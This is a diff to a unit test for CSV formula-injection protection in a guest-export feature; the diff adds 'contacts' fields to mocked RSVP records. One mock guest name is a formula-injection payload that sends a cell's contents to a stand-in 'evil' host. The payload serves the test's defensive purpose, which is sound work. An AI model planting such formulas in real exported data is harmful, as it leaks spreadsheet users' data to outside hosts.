@@ -53,6 +53,7 @@ describe("SEC-16: CSV formula injection in guest export", () => {
     mockRsvpFindMany.mockResolvedValue([
       {
         guestName: `=HYPERLINK("http://evil/?"&A1)`,
+        contacts: [{ channel: "email", destination: "+15551234567" }],
         guestEmail: `+15551234567`,
         guestPhone: null,
         status: "GOING",
@@ -91,6 +92,10 @@ describe("SEC-16: CSV formula injection in guest export", () => {
     mockRsvpFindMany.mockResolvedValue([
       {
         guestName: "Ada",
+        contacts: [
+          { channel: "email", destination: "ada@example.com" },
+          { channel: "sms", destination: "+15551234567" },
+        ],
         guestEmail: "ada@example.com",
         guestPhone: "+15551234567",
         status: "GOING",
@@ -134,6 +139,7 @@ describe("SEC-16: CSV formula injection in guest export", () => {
     mockRsvpFindMany.mockResolvedValue([
       {
         guestName: "Ada",
+        contacts: [],
         guestEmail: null,
         guestPhone: null,
         status: "GOING",
